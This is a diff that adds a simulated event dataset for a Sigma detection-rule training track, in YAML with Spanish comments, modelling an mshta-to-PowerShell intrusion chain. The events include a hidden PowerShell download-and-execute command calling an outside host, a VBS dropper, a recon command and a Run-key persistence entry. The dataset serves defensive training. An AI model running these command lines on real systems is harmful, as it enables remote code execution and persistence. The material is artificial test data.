@@ -1,0 +1,128 @@
+# Ataque 017: mshta abre un HTML remoto (spec B6 §7 — sección Práctica Sigma)
+#
+# 🔒 Dataset de la pista Sigma. Lo lee el motor, no la consola.
+# Formato: events.yaml (cadena) + noise.yaml (ruido del escenario,
+# vacío acá). Los FP se miden contra sigma-datasets/benign-*.
+#
+# Anti-spoiler: host, usuario, artefactos e ids propios — nada de
+# datos de SC-001 ni de ningún otro escenario del camino.
+- id: ax-017-e01
+  ts: '2026-05-04T09:12:01Z'
+  type: file_create
+  host: WS-DES-11
+  user: ACME\j.peralta
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4710
+  file:
+    path: C:\Users\j.peralta\Downloads\informe_adjunto.hta
+    name: informe_adjunto.hta
+  hashes:
+    sha256: 9f2c4d17a1b8e35c6d0f42a77e1c9b53d8a4f6021c7e95b3d0a6f81c2e4b7d59
+- id: ax-017-e02
+  ts: '2026-05-04T09:12:04Z'
+  type: process_creation
+  host: WS-DES-11
+  user: ACME\j.peralta
+  parent:
+    image: C:\Windows\explorer.exe
+    pid: 3120
+  process:
+    image: C:\Windows\System32\mshta.exe
+    pid: 4802
+    cmdline: mshta.exe "http://cdn-updates-live.net/inv/notice.hta"
+  integrity: Medium
+- id: ax-017-e03
+  ts: '2026-05-04T09:12:07Z'
+  type: network_connection
+  host: WS-DES-11
+  user: ACME\j.peralta
+  process:
+    image: C:\Windows\System32\mshta.exe
+    pid: 4802
+  dst:
+    ip: 185.244.31.88
+    port: 443
+    hostname: cdn-updates-live.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 2140
+- id: ax-017-e04
+  ts: '2026-05-04T09:12:12Z'
+  type: process_creation
+  host: WS-DES-11
+  user: ACME\j.peralta
+  parent:
+    image: C:\Windows\System32\mshta.exe
+    pid: 4802
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4990
+    cmdline: powershell.exe -nop -w hidden -c "IEX((New-Object Net.WebClient).DownloadString('http://cdn-updates-live.net/inv/gate.ps1'))"
+  integrity: Medium
+- id: ax-017-e05
+  ts: '2026-05-04T09:12:15Z'
+  type: file_create
+  host: WS-DES-11
+  user: ACME\j.peralta
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4990
+  file:
+    path: C:\Users\j.peralta\AppData\Roaming\updchk.vbs
+    name: updchk.vbs
+  hashes:
+    sha256: 3b7e5a92c4d1f8065a2e7c31b9d04f68e1a5c7d23f9b6048e7d1a2c5f3b6e804
+- id: ax-017-e06
+  ts: '2026-05-04T09:12:19Z'
+  type: process_creation
+  host: WS-DES-11
+  user: ACME\j.peralta
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4990
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5033
+    cmdline: wscript.exe C:\Users\j.peralta\AppData\Roaming\updchk.vbs
+  integrity: Medium
+- id: ax-017-e07
+  ts: '2026-05-04T09:12:26Z'
+  type: network_connection
+  host: WS-DES-11
+  user: ACME\j.peralta
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5033
+  dst:
+    ip: 185.244.31.88
+    port: 443
+    hostname: cdn-updates-live.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 1884
+- id: ax-017-e08
+  ts: '2026-05-04T09:13:02Z'
+  type: process_creation
+  host: WS-DES-11
+  user: ACME\j.peralta
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5033
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5117
+    cmdline: cmd.exe /c whoami /all & systeminfo
+  integrity: Medium
+- id: ax-017-e09
+  ts: '2026-05-04T09:13:40Z'
+  type: registry_set
+  host: WS-DES-11
+  user: ACME\j.peralta
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5033
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: UpdChk
+    data: C:\Users\j.peralta\AppData\Roaming\updchk.vbs
